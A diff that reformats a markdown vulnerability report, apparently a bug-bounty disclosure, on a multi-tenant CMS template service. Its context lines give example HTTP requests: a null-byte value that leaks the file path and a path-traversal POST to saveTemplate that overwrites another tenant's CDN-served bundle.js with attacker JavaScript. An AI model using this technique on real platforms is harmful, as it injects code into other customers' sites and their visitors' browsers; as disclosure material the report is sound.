@@ -27,6 +27,7 @@ Severity: **P1** — every property loading victim's JS affected.
 Send malformed request forcing absolute-path error. Null byte (`profile=main%00`) common trigger.
 
 Reveals path template:
+
 ```
 /data/<platform>/accounts/<your-account>/templates/<profile>/<revision>/bundle.js
 ```
@@ -34,6 +35,7 @@ Reveals path template:
 ### Step 2 — Identify victim tenant's directory
 
 Same template with victim account ID:
+
 ```
 /data/<platform>/accounts/<victim-account>/templates/<profile>/<revision>/bundle.js
 ```
@@ -55,6 +57,7 @@ POST with traversal as path + JS payload as body. Platform writes to victim's CD
 ## Example Requests and Responses
 
 **Path disclosure:**
+
 ```http
 POST /urest/legacy/saveTemplate?utk=<session-token> HTTP/1.1
 Host: cms.target.example.com
@@ -68,6 +71,7 @@ Error writing file: /data/platform/accounts/attacker-account/templates/main/curr
 ```
 
 **Traversal write:**
+
 ```http
 POST /urest/legacy/saveTemplate?utk=<session-token> HTTP/1.1
 Host: cms.target.example.com
@@ -79,11 +83,13 @@ account=attacker-account&profile=main&type=revision&template=revision.loader
 ```
 
 HTTP 200 → platform writes to:
+
 ```
 /data/platform/accounts/victim-account/templates/main/current/bundle.js
 ```
 
 Served at:
+
 ```
 https://cdn.target.example.com/scripts/victim-account/main/prod/bundle.js
 ```
